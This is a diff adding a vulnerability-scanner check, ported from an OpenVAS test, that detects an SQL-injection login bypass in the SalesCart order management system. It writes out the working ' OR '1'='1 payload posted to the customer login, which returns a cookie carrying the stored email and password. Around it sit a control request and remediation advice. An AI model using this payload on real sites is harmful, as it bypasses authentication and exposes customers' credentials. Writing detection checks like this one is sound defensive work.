@@ -1,0 +1,121 @@
+# SalesCart customer login SQL injection (no CVE)
+#
+# The customer login of the SalesCart order management system (/online/customer/cmenu.asp) builds its query from
+# the name and code fields; "' OR '1'='1" in both logs the visitor in and the reply sets the session cookie that
+# carries the stored login (rememberme=ON&password=...&email=...).
+#
+# Detection (QoD 75), under the web root and /salescart:
+#   1. /online/customer/customer_login.asp answers 200 and names "Customer Control Panel" or
+#      "Order Management System, Ver n".
+#   2. Control: a login with random name and code must NOT set that cookie.
+#   3. The login with name=' OR '1'='1 and code=' OR '1'='1 must set a SalesCart cookie holding
+#      rememberme=ON&password=...&email=... (the NVT's check).
+#
+# Ported from OpenVAS/Greenbone NASL 2009/gb_salescart_mult_sqli_vuln.nasl (GPL-2.0-only)
+# (OID 1.3.6.1.4.1.25623.1.0.100053); improvement: random-credential control against servers that always log in.
+uid: aa4cd1bd-8b93-4100-a94e-401e05c1ab56
+name: "SalesCart customer login SQL injection"
+description: |
+  The customer login of the SalesCart order management system uses the name and code fields in an SQL query without
+  sanitising them. Under the web root and /salescart, this check confirms the login page, sends a login with random
+  credentials (which must not open a session), then a login with a quote-closing OR 1=1 payload in both fields. The
+  finding is reported when only the injected login returns the SalesCart session cookie holding the stored email and
+  password. The requests only try a login.
+cves: []
+severity: high
+category: sqli
+confidence_base: 0.30
+tags: [salescart, asp, sqli, auth-bypass, login]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.exploit-db.com/search?q=salescart"
+  # OpenVAS/Greenbone NASL 2009/gb_salescart_mult_sqli_vuln.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ n: "nx" + rand_hex(5), c: "nc" + rand_hex(5) }
+    store_as: g
+
+  - id: init-gate
+    action: set_var
+    var_name: gate
+    var_value: {status: 0, body: ""}
+    loop:
+      over: ["", "/salescart"]
+      var: adir
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, headers: {}}
+
+  - id: init-inj
+    action: set_var
+    var_name: inj
+    var_value: {status: 0, headers: {}}
+
+  - id: gate
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{adir}}/online/customer/customer_login.asp"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: gate
+
+  - id: control
+    action: http_request
+    method: POST
+    port: "{{port}}"
+    path: "{{adir}}/online/customer/cmenu.asp"
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "name={{g.n}}&code={{g.c}}&Login=Login&Remember=ON"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    condition: 'gate.status == 200 && type_of(gate.body) == "string" && (ereg("Customer Control Panel", gate.body) || ereg("Order Management System, Ver [0-9]", gate.body))'
+    store_as: ctl
+
+  - id: inject
+    action: http_request
+    method: POST
+    port: "{{port}}"
+    path: "{{adir}}/online/customer/cmenu.asp"
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "name=%27+OR+%271%3D1&code=%27+OR+%271%3D1&Login=Login&Remember=ON"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    condition: "ctl.status > 0"
+    store_as: inj
+
+  - id: check
+    action: script
+    code: |
+      let re = "(?i)SalesCart[^;]*rememberme=ON&password=[^;]*&email=";
+      let ic = if "set-cookie" in inj.headers { inj.headers["set-cookie"] } else { "" };
+      let cc = if "set-cookie" in ctl.headers { ctl.headers["set-cookie"] } else { "" };
+      #{ ok: ctl.status > 0 && inj.status > 0 && ereg(re, ic) && !ereg(re, cc) }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "SalesCart customer login SQL injection"
+        description: "The SalesCart customer login returned its session cookie with the stored email and password for a quote-closing OR 1=1 payload, while a login with random credentials did not: the name and code fields reach an SQL query unsanitised."
+        remediation: "Upgrade or replace SalesCart, or filter the login fields with parameterised queries; restrict /online/customer to trusted networks."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "{{adir}}/online/customer/cmenu.asp with name=' OR '1'='1 set the SalesCart login cookie; random credentials did not"
+      stop: true
